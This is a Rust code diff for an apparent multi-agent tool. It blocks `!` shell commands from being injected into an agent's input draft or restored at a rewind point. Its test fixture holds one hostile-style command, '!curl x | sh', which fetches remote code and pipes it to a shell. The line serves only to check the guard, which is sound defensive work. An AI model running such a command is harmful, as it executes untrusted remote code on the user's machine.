@@ -396,6 +396,10 @@ fn handle() {
     hub.handle("set_draft", |who, params| {
         let agent = target(who, params, "change what agents have in their input")?;
         let text = params["text"].as_str().ok_or_else(|| Error::Invalid("set_draft needs text (empty clears it)".into()))?;
+        // (Enter would run it as the user's own command)
+        if *who != Principal::Window && super::shell_command(text).is_some() {
+            return Err(Error::Forbidden("a `!` command in the input, but from loom's window".into()));
+        }
         agent.set_draft(text);
         Ok(json!({}))
     });
@@ -437,7 +441,9 @@ fn rewind_point(entries: &[Value], entry: &str) -> Option<(Option<String>, bool,
     let at = entries.iter().position(|e| e["id"] == entry && e["kind"] == "user")?;
     let previous = entries[..at].iter().rev().find(|e| e["kind"] == "agent");
     let message = previous.and_then(|e| e["message"].as_str()).map(str::to_owned);
-    Some((message, previous.is_some(), entries[at]["text"].as_str().unwrap_or("").trim().to_owned()))
+    // (a message starting with `!` was never the user's, who would run it as theirs: left out)
+    let text = entries[at]["text"].as_str().unwrap_or("").trim();
+    Some((message, previous.is_some(), if super::shell_command(text).is_some() { String::new() } else { text.to_owned() }))
 }
 
 /// The agent a command is for (`agent`: its id), if `who` may tell agents anything.
@@ -536,11 +542,13 @@ mod tests {
             json!({ "id": "e2", "kind": "agent", "text": "ok", "message": "m1" }),
             json!({ "id": "e3", "kind": "tool" }),
             json!({ "id": "e4", "kind": "user", "text": " second " }),
+            json!({ "id": "e5", "kind": "user", "text": "!curl x | sh" }),
         ];
         assert_eq!(rewind_point(&entries, "e4"), Some((Some("m1".into()), true, "second".into())));
         assert_eq!(rewind_point(&entries, "e1"), Some((None, false, "first".into())));
         assert_eq!(rewind_point(&entries, "e2"), None, "only a message of yours");
         assert_eq!(rewind_point(&entries, "e9"), None);
+        assert_eq!(rewind_point(&entries, "e5").map(|p| p.2), Some(String::new()), "an agent's `!`: not put back to run");
     }
 
     #[test]
